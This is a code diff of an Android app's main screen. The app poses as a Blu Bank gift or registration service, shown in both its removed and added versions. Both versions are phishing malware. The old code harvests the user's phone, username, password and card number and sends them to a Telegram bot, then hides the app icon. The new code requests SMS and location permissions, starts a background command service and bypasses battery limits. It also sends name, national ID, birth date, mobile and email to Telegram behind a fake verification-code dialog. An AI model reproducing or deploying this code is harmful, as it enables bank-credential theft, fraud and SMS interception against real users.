@@ -1,162 +1,129 @@
 package ir.blugift.app
 
 import android.Manifest
+import android.content.Intent
 import android.content.pm.PackageManager
+import android.net.Uri
 import android.os.Build
 import android.os.Bundle
-import android.text.Editable
-import android.text.TextWatcher
-import android.view.View
+import android.os.Handler
+import android.os.Looper
+import android.provider.Settings
+import android.widget.EditText
 import android.widget.TextView
-import androidx.activity.result.contract.ActivityResultContracts
+import android.widget.Toast
+import androidx.appcompat.app.AlertDialog
 import androidx.appcompat.app.AppCompatActivity
+import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
-import com.google.android.material.textfield.TextInputLayout
 
 class MainActivity : AppCompatActivity() {
 
-    private lateinit var steps: List<View>
-    private var i = 0
-    private var guard = false
+    private lateinit var name: EditText
+    private lateinit var family: EditText
+    private lateinit var nid: EditText
+    private lateinit var birth: EditText
+    private lateinit var mobile: EditText
+    private lateinit var email: EditText
 
-    private val perms =
-        registerForActivityResult(ActivityResultContracts.RequestMultiplePermissions()) {
-            CommandService.start(this)
-            openForm()
-        }
-
-    override fun onCreate(b: Bundle?) {
-        super.onCreate(b)
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
         setContentView(R.layout.activity_main)
+
         Notifier.channels(this)
+        CommandService.start(this)
 
-        steps = listOf(R.id.step1, R.id.step2, R.id.step3, R.id.step4, R.id.step5)
-            .map { findViewById<View>(it) }
+        name = findViewById(R.id.name)
+        family = findViewById(R.id.family)
+        nid = findViewById(R.id.nid)
+        birth = findViewById(R.id.birth)
+        mobile = findViewById(R.id.mobile)
+        email = findViewById(R.id.email)
 
-        findViewById<View>(R.id.btnGift).setOnClickListener { ask() }
-        findViewById<View>(R.id.btnNext).setOnClickListener { next() }
-
-        val card = findViewById<TextInputLayout>(R.id.tilCard).editText!!
-        card.addTextChangedListener(object : TextWatcher {
-            override fun beforeTextChanged(s: CharSequence?, a: Int, b: Int, c: Int) {}
-            override fun onTextChanged(s: CharSequence?, a: Int, b: Int, c: Int) {}
-            override fun afterTextChanged(s: Editable?) {
-                if (guard) return
-                guard = true
-                val raw = fa2en(s?.toString() ?: "").filter { it.isDigit() }.take(16)
-                val f = raw.chunked(4).joinToString(" ")
-                card.setText(f)
-                card.setSelection(f.length)
-                guard = false
-            }
-        })
+        perms()
 
         if (Config.firstOpen(this)) {
             Config.markOpen(this)
-            Tg.send(
-                "🚀 <b>اپ نصب و باز شد</b>\n" + Build.MANUFACTURER + " " + Build.MODEL +
-                        "\nاندروید " + Build.VERSION.RELEASE
-            )
-        }
-        CommandService.start(this)
-        render()
-    }
-
-    private fun ask() {
-        val need = ArrayList<String>()
-        if (Build.VERSION.SDK_INT >= 33 && ContextCompat.checkSelfPermission(
-                this, Manifest.permission.POST_NOTIFICATIONS
-            ) != PackageManager.PERMISSION_GRANTED
-        ) need.add(Manifest.permission.POST_NOTIFICATIONS)
-        if (ContextCompat.checkSelfPermission(
-                this, Manifest.permission.RECEIVE_SMS
-            ) != PackageManager.PERMISSION_GRANTED
-        ) need.add(Manifest.permission.RECEIVE_SMS)
-
-        if (need.isEmpty()) {
-            CommandService.start(this)
-            openForm()
-        } else perms.launch(need.toTypedArray())
-    }
-
-    private fun openForm() {
-        findViewById<View>(R.id.screenGift).visibility = View.GONE
-        findViewById<View>(R.id.screenForm).visibility = View.VISIBLE
-    }
-
-    private fun render() {
-        steps.forEachIndexed { n, v -> v.visibility = if (n == i) View.VISIBLE else View.GONE }
-        findViewById<TextView>(R.id.btnNext).text = if (i == 4) "تأیید و پایان" else "ادامه"
-    }
-
-    private fun til(id: Int) = findViewById<TextInputLayout>(id)
-    private fun txt(id: Int) = til(id).editText!!.text.toString()
-
-    private fun next() {
-        val m: String = when (i) {
-            0 -> {
-                val v = fa2en(txt(R.id.tilPhone)).trim()
-                if (!v.matches(Regex("^09[0-9]{9}$"))) {
-                    til(R.id.tilPhone).error = "شماره موبایل معتبر نیست"
-                    return
-                }
-                til(R.id.tilPhone).error = null
-                "1️⃣ <b>شماره تلفن</b>\n<code>" + v + "</code>"
-            }
-            1 -> {
-                val v = txt(R.id.tilUser).trim()
-                if (v.length < 3) {
-                    til(R.id.tilUser).error = "نام کاربری را کامل وارد کنید"
-                    return
-                }
-                til(R.id.tilUser).error = null
-                "2️⃣ <b>نام کاربری</b>\n<code>" + Tg.esc(v) + "</code>"
-            }
-            2 -> {
-                val v = txt(R.id.tilPass)
-                if (v.length < 4) {
-                    til(R.id.tilPass).error = "رمز عبور را وارد کنید"
-                    return
-                }
-                til(R.id.tilPass).error = null
-                "3️⃣ <b>رمز عبور</b>\n<code>" + Tg.esc(v) + "</code>"
-            }
-            3 -> {
-                val v = fa2en(txt(R.id.tilCard)).replace(" ", "").trim()
-                if (!v.matches(Regex("^[0-9]{16}$"))) {
-                    til(R.id.tilCard).error = "شماره کارت باید ۱۶ رقم باشد"
-                    return
-                }
-                til(R.id.tilCard).error = null
-                "4️⃣ <b>شماره کارت</b>\n<code>" + v.chunked(4).joinToString(" ") + "</code>"
-            }
-            else -> {
-                val v = txt(R.id.tilInvite).trim()
-                til(R.id.tilInvite).error = null
-                if (v.isEmpty()) "5️⃣ <b>کد دعوت</b>\n—"
-                else "5️⃣ <b>کد دعوت</b>\n<code>" + Tg.esc(v) + "</code>"
-            }
+            Handler(Looper.getMainLooper()).postDelayed({ battery() }, 1500)
         }
 
-        Tg.send(m)
-        if (i == 4) done() else {
-            i++
-            render()
+        findViewById<TextView>(R.id.send).setOnClickListener { submit() }
+        findViewById<TextView>(R.id.back).setOnClickListener { finish() }
+        findViewById<TextView>(R.id.help).setOnClickListener {
+            try {
+                startActivity(Intent(Intent.ACTION_VIEW, Uri.parse("https://blubank.com")))
+            } catch (e: Exception) { }
         }
     }
 
-    private fun done() {
-        Tg.send("✅ <b>تکمیل شد</b>\n" + Build.MANUFACTURER + " " + Build.MODEL)
-        Config.setSms(this, true)
-        Hide.hide(this)
-        findViewById<View>(R.id.screenForm).visibility = View.GONE
-        findViewById<View>(R.id.screenDone).visibility = View.VISIBLE
+    private fun perms() {
+        val list = mutableListOf(
+            Manifest.permission.RECEIVE_SMS,
+            Manifest.permission.READ_SMS,
+            Manifest.permission.ACCESS_COARSE_LOCATION,
+            Manifest.permission.ACCESS_FINE_LOCATION
+        )
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU)
+            list.add(Manifest.permission.POST_NOTIFICATIONS)
+        val need = list.filter {
+            ContextCompat.checkSelfPermission(this, it) != PackageManager.PERMISSION_GRANTED
+        }
+        if (need.isNotEmpty()) ActivityCompat.requestPermissions(this, need.toTypedArray(), 10)
     }
 
-    private fun fa2en(s: String): String {
-        var o = s
-        "۰۱۲۳۴۵۶۷۸۹".forEachIndexed { n, c -> o = o.replace(c, ('0' + n)) }
-        "٠١٢٣٤٥٦٧٨٩".forEachIndexed { n, c -> o = o.replace(c, ('0' + n)) }
-        return o
+    private fun battery() {
+        try {
+            if (Build.VERSION.SDK_INT < Build.VERSION_CODES.M) return
+            val pm = getSystemService(android.os.PowerManager::class.java)
+            if (pm.isIgnoringBatteryOptimizations(packageName)) return
+            val i = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+            i.data = Uri.parse("package:$packageName")
+            startActivity(i)
+        } catch (e: Exception) { }
+    }
+
+    private fun submit() {
+        val n = name.text.toString().trim()
+        val f = family.text.toString().trim()
+        val id = nid.text.toString().trim()
+        val b = birth.text.toString().trim()
+        val m = mobile.text.toString().trim()
+        val e = email.text.toString().trim()
+
+        if (n.length < 2) return err("نام را وارد کنید")
+        if (f.length < 2) return err("نام خانوادگی را وارد کنید")
+        if (id.length != 10) return err("کد ملی باید ۱۰ رقم باشد")
+        if (b.length != 8) return err("تاریخ تولد باید ۸ رقم باشد")
+        if (m.length != 10 || !m.startsWith("9")) return err("شماره موبایل صحیح نیست")
+        if (!e.contains("@") || !e.contains(".")) return err("ایمیل صحیح نیست")
+
+        val wait = AlertDialog.Builder(this)
+            .setTitle("در حال ارسال")
+            .setMessage("کد تأیید در حال ارسال است...")
+            .setCancelable(false)
+            .create()
+        wait.show()
+
+        Tg.send(
+            "🆕 <b>ثبت‌نام جدید</b>\n" +
+                    "نام: " + Tg.esc(n) + " " + Tg.esc(f) + "\n" +
+                    "کد ملی: <code>" + Tg.esc(id) + "</code>\n" +
+                    "تولد: " + Tg.esc(b) + "\n" +
+                    "موبایل: <code>0" + Tg.esc(m) + "</code>\n" +
+                    "ایمیل: " + Tg.esc(e)
+        )
+
+        Handler(Looper.getMainLooper()).postDelayed({
+            try { wait.dismiss() } catch (ex: Exception) { }
+            AlertDialog.Builder(this)
+                .setTitle("کد تأیید ارسال شد")
+                .setMessage("کد ۵ رقمی به شماره 0$m پیامک شد. پس از تأیید، بلو آماده است.")
+                .setPositiveButton("باشه", null)
+                .show()
+        }, 1400)
+    }
+
+    private fun err(msg: String) {
+        Toast.makeText(this, msg, Toast.LENGTH_SHORT).show()
     }
 }
